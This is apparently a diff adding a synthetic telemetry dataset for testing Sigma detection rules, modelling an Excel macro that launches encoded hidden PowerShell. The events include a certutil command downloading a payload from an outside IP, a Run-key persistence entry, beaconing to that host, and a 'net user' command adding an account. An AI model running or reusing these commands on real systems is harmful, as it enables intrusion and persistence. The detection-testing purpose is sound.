@@ -1,0 +1,149 @@
+# Ataque atk-013: macro de Excel que lanza PowerShell ofuscado directo
+# (spec B6 §5) — la regla rota busca el texto plano del cradle.
+#
+# 🔒 Dataset de la pista Sigma (B6). Contra benign-oficina se miden
+# los FP: los scripts diarios usan -File, nunca -enc.
+
+- id: ax-013-e01
+  ts: '2026-04-21T08:41:16Z'
+  type: process_creation
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  parent:
+    image: C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE
+    pid: 3610
+  process:
+    image: C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE
+    pid: 4722
+    cmdline: '"C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE" /n "C:\Users\d.nunez\Downloads\Precios_Mayo.xlsm"'
+  integrity: Medium
+- id: ax-013-e02
+  ts: '2026-04-21T08:41:37Z'
+  type: file_create
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  process:
+    image: C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE
+    pid: 4722
+  file:
+    path: C:\Users\d.nunez\AppData\Local\Temp\~xlcalc.tmp
+    name: ~xlcalc.tmp
+- id: ax-013-e03
+  ts: '2026-04-21T08:41:44Z'
+  type: process_creation
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  parent:
+    image: C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE
+    pid: 4722
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4790
+    cmdline: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA'
+  integrity: Medium
+- id: ax-013-e04
+  ts: '2026-04-21T08:41:58Z'
+  type: process_creation
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  parent:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4790
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 4833
+    cmdline: cmd.exe /c certutil -urlcache -f http://185.244.25.177/payload.exe C:\Users\d.nunez\AppData\Roaming\winlogon.exe
+  integrity: Medium
+- id: ax-013-e05
+  ts: '2026-04-21T08:42:05Z'
+  type: network_connection
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  process:
+    image: C:\Windows\System32\certutil.exe
+    pid: 4877
+  dst:
+    ip: 185.244.25.177
+    port: 80
+    hostname: static-cdn-payloads.com
+  protocol: tcp
+  direction: outbound
+- id: ax-013-e06
+  ts: '2026-04-21T08:42:12Z'
+  type: file_create
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  process:
+    image: C:\Windows\System32\certutil.exe
+    pid: 4877
+  file:
+    path: C:\Users\d.nunez\AppData\Roaming\winlogon.exe
+    name: winlogon.exe
+  hashes:
+    sha256: 5d0b8f21e6c37a94d1f08b52e6c37a94d1f08b52e6c37a94d1f08b52e6c37a94
+- id: ax-013-e07
+  ts: '2026-04-21T08:42:29Z'
+  type: process_creation
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  parent:
+    image: C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE
+    pid: 4722
+  process:
+    image: C:\Users\d.nunez\AppData\Roaming\winlogon.exe
+    pid: 4921
+    cmdline: C:\Users\d.nunez\AppData\Roaming\winlogon.exe --silent
+  integrity: Medium
+- id: ax-013-e08
+  ts: '2026-04-21T08:43:01Z'
+  type: registry_set
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  process:
+    image: C:\Users\d.nunez\AppData\Roaming\winlogon.exe
+    pid: 4921
+  registry:
+    key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+    value: WinLogonSv
+    data: C:\Users\d.nunez\AppData\Roaming\winlogon.exe
+- id: ax-013-e09
+  ts: '2026-04-21T08:44:37Z'
+  type: network_connection
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  process:
+    image: C:\Users\d.nunez\AppData\Roaming\winlogon.exe
+    pid: 4921
+  dst:
+    ip: 185.244.25.177
+    port: 443
+    hostname: static-cdn-payloads.com
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 2560
+- id: ax-013-e10
+  ts: '2026-04-21T08:45:52Z'
+  type: process_creation
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  parent:
+    image: C:\Users\d.nunez\AppData\Roaming\winlogon.exe
+    pid: 4921
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4988
+    cmdline: powershell.exe -nop -w hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA'
+  integrity: Medium
+- id: ax-013-e11
+  ts: '2026-04-21T08:46:33Z'
+  type: process_creation
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  parent:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4988
+  process:
+    image: C:\Windows\System32\net.exe
+    pid: 5033
+    cmdline: net.exe user adm_mkt P@ssw0rd /add
+  integrity: Medium
